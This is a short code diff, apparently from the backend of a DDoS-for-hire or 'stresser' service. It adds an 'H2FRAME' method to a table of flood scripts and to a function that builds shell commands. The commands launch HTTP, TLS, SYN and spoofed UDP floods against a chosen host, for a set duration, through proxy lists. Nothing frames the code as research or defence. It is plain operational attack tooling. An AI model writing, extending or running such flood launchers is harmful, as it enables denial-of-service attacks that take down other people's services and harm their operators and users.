@@ -16,6 +16,7 @@ const methods = {
   TLSV3: 'tlsv3.js',
   UDPBYPASS: 'spoof',
   FLOODV2: 'm-flood.js',
+  H2FRAME: 'frame.js',
   HTTPS: 'https.js',
   SCRAPE: 'sc.js',
   BROWSER: 'browser.js',
@@ -38,6 +39,7 @@ function generateCommand(method, host, time, port) {
     case 'FLOOD':     return `node flood.js ${host} ${time} 50 4 proxy.txt`;
     case 'FLOODX':    return `node floodx.js ${host} ${time} 8 3 proxy.txt`;
     case 'FLOODV2':   return `node m-flood.js ${host} ${time} 32 4 proxy.txt --full`;
+    case 'H2FRAME':   return `node frame.js ${host} ${time} 64 4 proxy.txt --full`;
     case 'TCPSYN':    return `./coli ${host} ${port} 16 ${time}`;
     case 'TLSV2':     return `node tlsv2.js ${host} ${time} 64 4 proxy.txt`;
     case 'HTRLS':     return `.node https.js ${host} ${time} 32 4 proxy.txt --bfm true --cache true`;
